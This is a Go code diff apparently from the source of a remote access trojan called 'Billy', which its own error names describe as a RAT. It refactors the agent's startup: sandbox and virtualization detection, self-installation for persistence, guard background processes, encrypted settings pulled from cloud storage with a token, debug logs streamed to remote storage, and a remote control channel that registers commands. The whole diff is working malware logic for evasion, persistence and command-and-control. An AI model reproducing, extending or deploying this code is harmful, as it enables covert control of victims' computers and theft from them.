@@ -6,6 +6,7 @@ import (
 	"Billy/agent/internal/MITRE/persistence"
 	"Billy/agent/internal/MITRE/virtualization"
 	"Billy/agent/internal/config"
+	"Billy/agent/internal/i18n"
 	"Billy/agent/internal/logger"
 	"Billy/agent/internal/modcore"
 	"Billy/agent/internal/modcore/registry"
@@ -13,34 +14,81 @@ import (
 	"Billy/pkg/controlChannel"
 	"Billy/pkg/errs"
 	"Billy/pkg/settings"
+	"Billy/pkg/storage"
+	"io"
+	"log/slog"
 	"os"
 	"path/filepath"
 )
 
-func Run() error {
+func Run() {
+	if err := runMITRE(); err != nil {
+		return
+	}
+
+	c, err := config.Load()
+	if err != nil {
+		return
+	}
+
+	s := c.CloudStorageFactory(filepath.Join(constants.StorageRoot, c.BranchPath), c.CloudStorageToken)
+
+	if err := settings.Load(s, constants.BranchConfigFile, c.EncryptionKeys); err != nil {
+		return
+	}
+
+	storage_logger := initLogger(c, s)
+	defer safetyExit(storage_logger)
+
+	if err := setLocale(); err != nil {
+		logger.Info("Failed to set locale: " + err.Error())
+	}
+
+	if err := initializeModules(); err != nil {
+		logger.Info("Failed to initialize modules: " + err.Error())
+		return
+	}
+
+	if err := runControlChannel(c); err != nil {
+		logger.Info("Failed to run control channel: " + err.Error())
+		return
+	}
+}
+
+func initLogger(c *config.Config, s storage.CloudStorage) *logger.StorageWriter {
+	remoteWriter := logger.NewStorageWriter(c, s)
+	multiOutput := io.MultiWriter(os.Stdout, remoteWriter)
+
+	logger.Init(logger.Config{
+		Level:     slog.LevelDebug,
+		AddSource: true,
+		JSON:      false,
+		Output:    multiOutput,
+	})
+
+	return remoteWriter
+}
+
+func safetyExit(l *logger.StorageWriter) error {
+	return l.Close()
+}
+
+func runMITRE() error {
 	Virtualization := virtualization.New()
 	Persistence := persistence.New()
+	Guardprocesses := guardprocesses.New()
 
 	if !Virtualization.Check() {
 		return errs.ErrRATSandBoxDetected
 	}
 
 	if !Persistence.CheckExists() {
-		if err := selfInstalling(); err != nil {
-			return err
-		}
-	} else {
-
-		guardprocesses.New().BackgroundTasks()
-
-		if err := initializeModules(); err != nil {
-			return err
-		}
-
-		if err := runControlChannel(); err != nil {
-			return err
-		}
+		selfInstalling()
+		return errs.ErrRATFileLaunchedFromWrongLocation
 	}
+
+	Guardprocesses.BackgroundTasks()
+
 	return nil
 }
 
@@ -58,21 +106,21 @@ func selfInstalling() error {
 	return persistence.New().Setup()
 }
 
-func runControlChannel() error {
-	c, err := config.Load()
-	if err != nil {
+func setLocale() error {
+	s := settings.Get()
+
+	if err := i18n.Init(i18n.LangEN); err != nil {
 		return err
 	}
 
-	storage := c.CloudStorageFactory(constants.StorageRoot, c.CloudStorageToken)
+	i18n.SetLanguage(s.General.Language)
+	return nil
+}
 
+func runControlChannel(c *config.Config) error {
 	cc := c.ControlChannelFactory(c.ControlChannelToken)
 
 	if err := registerCallbacksAndCommands(cc); err != nil {
-		return err
-	}
-
-	if err := settings.Load(storage, filepath.Join(c.BranchPath, constants.BranchConfigFile), c.EncryptionKeys); err != nil {
 		return err
 	}
 
